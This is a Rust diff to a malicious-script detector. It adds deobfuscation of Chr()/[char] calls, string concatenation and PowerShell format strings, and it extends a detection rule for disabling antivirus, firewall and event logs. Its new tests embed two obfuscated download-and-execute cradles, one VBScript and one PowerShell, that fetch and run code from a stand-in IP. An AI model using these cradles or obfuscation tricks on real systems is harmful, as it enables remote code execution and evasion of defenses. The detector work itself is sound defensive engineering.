@@ -137,14 +137,255 @@ fn unescape_hex_unicode_literals(text: &str) -> (String, usize) {
     (out, obf_alnum)
 }
 
-/// Strips PowerShell backtick (`` ` ``), cmd caret (`^`), and `\xNN`/`\u00NN` escape obfuscation
-/// before rule matching. Returns `(deobfuscated, obf_backticks, obf_carets, obf_hex_escapes)`.
+/// Folds inline `Chr(N)`, `ChrW(N)`, and `[char]N` character-code constructions across VBScript,
+/// PowerShell, and HTA (e.g. `Chr(112)&Chr(111)&Chr(119)` -> `pow`). Returns `(folded, count)`.
+fn fold_inline_char_calls(text: &str) -> (String, usize) {
+    let low = text.to_ascii_lowercase();
+    if !low.contains("chr(") && !low.contains("chrw(") && !low.contains("[char]") {
+        return (text.to_string(), 0);
+    }
+    let bytes = text.as_bytes();
+    let lb = low.as_bytes();
+    let mut out = String::with_capacity(text.len());
+    let mut folded = 0usize;
+    let mut last_was_folded = false;
+    let mut i = 0usize;
+
+    while i < bytes.len() {
+        // Strip `&` / `+` / whitespace glue between consecutive folded chars OR adjacent quoted string literals.
+        if last_was_folded {
+            let mut j = i;
+            while j < bytes.len() && matches!(bytes[j], b' ' | b'\t') {
+                j += 1;
+            }
+            if j < bytes.len() && (bytes[j] == b'&' || bytes[j] == b'+') {
+                let mut k = j + 1;
+                while k < bytes.len() && matches!(bytes[k], b' ' | b'\t') {
+                    k += 1;
+                }
+                if lb[k..].starts_with(b"chr(")
+                    || lb[k..].starts_with(b"chrw(")
+                    || lb[k..].starts_with(b"[char]")
+                {
+                    i = k;
+                    continue;
+                }
+                if k < bytes.len() && (bytes[k] == b'"' || bytes[k] == b'\'') {
+                    i = k + 1;
+                    last_was_folded = false;
+                    continue;
+                }
+            }
+        }
+        // Also strip closing quote + `&`/`+` directly before `Chr(`/`ChrW(`/`[char]`.
+        if (bytes[i] == b'"' || bytes[i] == b'\'') && i + 1 < bytes.len() {
+            let mut j = i + 1;
+            while j < bytes.len() && matches!(bytes[j], b' ' | b'\t') {
+                j += 1;
+            }
+            if j < bytes.len() && (bytes[j] == b'&' || bytes[j] == b'+') {
+                let mut k = j + 1;
+                while k < bytes.len() && matches!(bytes[k], b' ' | b'\t') {
+                    k += 1;
+                }
+                if lb[k..].starts_with(b"chr(")
+                    || lb[k..].starts_with(b"chrw(")
+                    || lb[k..].starts_with(b"[char]")
+                {
+                    i = k;
+                    continue;
+                }
+            }
+        }
+
+        let parsed: Option<(u8, usize)> = if lb[i..].starts_with(b"chr(") || lb[i..].starts_with(b"chrw(") {
+            let open = if lb[i + 3] == b'(' { i + 4 } else { i + 5 };
+            let mut j = open;
+            while j < bytes.len() && bytes[j].is_ascii_whitespace() {
+                j += 1;
+            }
+            let ns = j;
+            while j < bytes.len() && bytes[j].is_ascii_digit() {
+                j += 1;
+            }
+            let ne = j;
+            while j < bytes.len() && bytes[j].is_ascii_whitespace() {
+                j += 1;
+            }
+            if ne > ns
+                && j < bytes.len()
+                && bytes[j] == b')'
+                && let Ok(v) = text[ns..ne].parse::<u32>()
+                && (9..=126).contains(&v)
+            {
+                Some((v as u8, j + 1))
+            } else {
+                None
+            }
+        } else if lb[i..].starts_with(b"[char]") {
+            let mut j = i + 6;
+            while j < bytes.len() && bytes[j].is_ascii_whitespace() {
+                j += 1;
+            }
+            let ns = j;
+            while j < bytes.len() && bytes[j].is_ascii_digit() {
+                j += 1;
+            }
+            if j > ns
+                && let Ok(v) = text[ns..j].parse::<u32>()
+                && (9..=126).contains(&v)
+            {
+                Some((v as u8, j))
+            } else {
+                None
+            }
+        } else {
+            None
+        };
+
+        if let Some((ch_byte, next_i)) = parsed {
+            out.push(ch_byte as char);
+            folded += 1;
+            last_was_folded = true;
+            i = next_i;
+        } else {
+            let ch = text[i..].chars().next().unwrap_or('\0');
+            out.push(ch);
+            if !matches!(ch, ' ' | '\t') {
+                last_was_folded = false;
+            }
+            i += ch.len_utf8();
+        }
+    }
+    (out, folded)
+}
+
+/// Evaluates PowerShell literal `-f` format expressions (e.g. `"{1}{0}" -f 'ex','i'` -> `"iex"`).
+fn fold_ps_format_strings(text: &str) -> (String, usize) {
+    let low = text.to_ascii_lowercase();
+    if !low.contains("-f") || !text.contains('{') {
+        return (text.to_string(), 0);
+    }
+    let bytes = text.as_bytes();
+    let mut out = String::with_capacity(text.len());
+    let mut folded = 0usize;
+    let mut i = 0usize;
+
+    let parse_quoted = |pos: usize| -> Option<(String, usize)> {
+        if pos >= bytes.len() || (bytes[pos] != b'"' && bytes[pos] != b'\'') {
+            return None;
+        }
+        let q = bytes[pos];
+        let mut j = pos + 1;
+        while j < bytes.len() && bytes[j] != q {
+            if bytes[j] == b'`' && j + 1 < bytes.len() {
+                j += 2;
+            } else {
+                j += 1;
+            }
+        }
+        if j < bytes.len() && bytes[j] == q {
+            Some((text[pos + 1..j].to_string(), j + 1))
+        } else {
+            None
+        }
+    };
+
+    while i < bytes.len() {
+        if (bytes[i] == b'"' || bytes[i] == b'\'')
+            && let Some((fmt_str, after_fmt)) = parse_quoted(i)
+            && fmt_str.contains('{')
+            && fmt_str.len() <= 256
+        {
+            let mut j = after_fmt;
+            while j < bytes.len() && matches!(bytes[j], b' ' | b'\t') {
+                j += 1;
+            }
+            if j + 2 <= bytes.len()
+                && bytes[j] == b'-'
+                && (bytes[j + 1] == b'f' || bytes[j + 1] == b'F')
+                && (j + 2 == bytes.len() || bytes[j + 2].is_ascii_whitespace())
+            {
+                j += 2;
+                let mut args = Vec::new();
+                while j < bytes.len() && args.len() < 16 {
+                    while j < bytes.len() && matches!(bytes[j], b' ' | b'\t') {
+                        j += 1;
+                    }
+                    let Some((arg, next_j)) = parse_quoted(j) else { break };
+                    args.push(arg);
+                    j = next_j;
+                    while j < bytes.len() && matches!(bytes[j], b' ' | b'\t') {
+                        j += 1;
+                    }
+                    if j < bytes.len() && bytes[j] == b',' {
+                        j += 1;
+                    } else {
+                        break;
+                    }
+                }
+                if !args.is_empty() {
+                    let mut resolved = fmt_str;
+                    for (idx, val) in args.iter().enumerate() {
+                        resolved = resolved.replace(&format!("{{{idx}}}"), val);
+                    }
+                    out.push('"');
+                    out.push_str(&resolved);
+                    out.push('"');
+                    folded += 1;
+                    i = j;
+                    continue;
+                }
+            }
+        }
+        let ch = text[i..].chars().next().unwrap_or('\0');
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+    (out, folded)
+}
+
+/// Collapses adjacent quoted string literal concatenations (`'ht'+'tp://'`, `"WScript" & "." & "Shell"`).
+fn fold_adjacent_string_concat(text: &str) -> String {
+    let bytes = text.as_bytes();
+    let mut out = String::with_capacity(text.len());
+    let mut i = 0usize;
+    while i < bytes.len() {
+        if bytes[i] == b'"' || bytes[i] == b'\'' {
+            let q = bytes[i];
+            let mut j = i + 1;
+            while j < bytes.len() && matches!(bytes[j], b' ' | b'\t') {
+                j += 1;
+            }
+            if j < bytes.len() && (bytes[j] == b'+' || bytes[j] == b'&') {
+                let mut k = j + 1;
+                while k < bytes.len() && matches!(bytes[k], b' ' | b'\t') {
+                    k += 1;
+                }
+                if k < bytes.len() && bytes[k] == q {
+                    i = k + 1;
+                    continue;
+                }
+            }
+        }
+        let ch = text[i..].chars().next().unwrap_or('\0');
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+    out
+}
+
+/// Strips PowerShell backtick (`` ` ``), cmd caret (`^`), `\xNN`/`\u00NN`, inline `Chr()`/`[char]`,
+/// adjacent string literal concat, and literal `-f` format-string obfuscation before rule matching.
 fn deobfuscate_script_text(text: &str) -> (String, usize, usize, usize) {
     let (unesc, obf_hex_escapes) = unescape_hex_unicode_literals(text);
-    let mut out = String::with_capacity(unesc.len());
+    let (char_folded, obf_chars) = fold_inline_char_calls(&unesc);
+    let concat_folded = fold_adjacent_string_concat(&char_folded);
+    let (fmt_folded, obf_fmts) = fold_ps_format_strings(&concat_folded);
+    let mut out = String::with_capacity(fmt_folded.len());
     let mut obf_backticks = 0usize;
     let mut obf_carets = 0usize;
-    let mut chars = unesc.chars().peekable();
+    let mut chars = fmt_folded.chars().peekable();
     let mut prev_alnum = false;
     while let Some(ch) = chars.next() {
         if ch == '`' {
@@ -173,7 +414,8 @@ fn deobfuscate_script_text(text: &str) -> (String, usize, usize, usize) {
         prev_alnum = ch.is_ascii_alphanumeric();
         out.push(ch);
     }
-    (out, obf_backticks, obf_carets, obf_hex_escapes)
+    let obf_extra = obf_hex_escapes.saturating_add(obf_chars).saturating_add(obf_fmts * 4);
+    (out, obf_backticks, obf_carets, obf_extra)
 }
 
 fn has_ascii_word(haystack: &str, word: &str) -> bool {
@@ -499,12 +741,14 @@ fn score_script_text(
         );
     }
 
-    // 3. Disabling Windows Defender / tampering with AV exclusions.
+    // 3. Disabling Windows Defender / firewall / event logs / tampering with AV exclusions or AMSI.
     let tampers_av = (lower.contains("set-mppreference") && lower.contains("disablerealtimemonitoring"))
         || (lower.contains("add-mppreference") && lower.contains("exclusionpath"))
+        || (lower.contains("set-netfirewallprofile") && lower.contains("false"))
+        || lower.contains("clear-eventlog")
         || (lower.contains("amsiutils") && lower.contains("setvalue"));
     if tampers_av {
-        push("SCRIPT.AV_TAMPER", 60, "Attempts to disable real-time AV protection, add exclusions, or patch AMSI", Some("T1562.001"));
+        push("SCRIPT.AV_TAMPER", 60, "Attempts to disable AV/firewall protection, clear event logs, add exclusions, or patch AMSI", Some("T1562.001"));
     }
 
     // 4. Hidden / bypassed PowerShell invocation flags stacked together (token prefix parser).
@@ -958,5 +1202,16 @@ mod utf16_tests {
         let mut f8 = Vec::new();
         assert!(analyze_script_content(Path::new("rev.ps1"), rev_ps, &mut f8));
         assert!(score_findings(&f8) >= 70, "Reversed PS cradle must be MALICIOUS: {f8:?}");
+
+        // 7. VBScript Chr() concat (including mixed literal `&` glue) + PowerShell -f format reordering
+        let vbs_chr = br#"Dim o: Set o = CreateObject(Chr(87)&Chr(83)&Chr(99)&Chr(114)&Chr(105)&Chr(112)&Chr(116)&Chr(46)&Chr(83)&Chr(104)&Chr(101)&Chr(108)&Chr(108)): o.Run Chr(112)&Chr(111)&Chr(119)&Chr(101)&Chr(114)&Chr(115)&Chr(104)&Chr(101)&Chr(108)&Chr(108)&" -c " & Chr(34) & Chr(105)&Chr(114)&Chr(109)&Chr(32)&Chr(104)&Chr(116)&Chr(116)&Chr(112)&"://198.51.100.9/v | "&Chr(105)&Chr(101)&Chr(120)&Chr(34), 0, False"#;
+        let mut f9 = Vec::new();
+        assert!(analyze_script_content(Path::new("chr.vbs"), vbs_chr, &mut f9));
+        assert!(score_findings(&f9) >= 70, "VBS Chr() mixed concat must be MALICIOUS: {f9:?}");
+
+        let ps_fmt = br#"&("{1}{0}" -f 'ex','i') ((New-Object ("{1}{0}{2}" -f 'Web','Net.','Client')).("{2}{0}{1}" -f 'load','String','Down').Invoke(("{0}{1}198.51.100.9/f" -f 'http','://')))"#;
+        let mut f10 = Vec::new();
+        assert!(analyze_script_content(Path::new("fmt.ps1"), ps_fmt, &mut f10));
+        assert!(score_findings(&f10) >= 70, "PowerShell -f format obf must be MALICIOUS: {f10:?}");
     }
 }
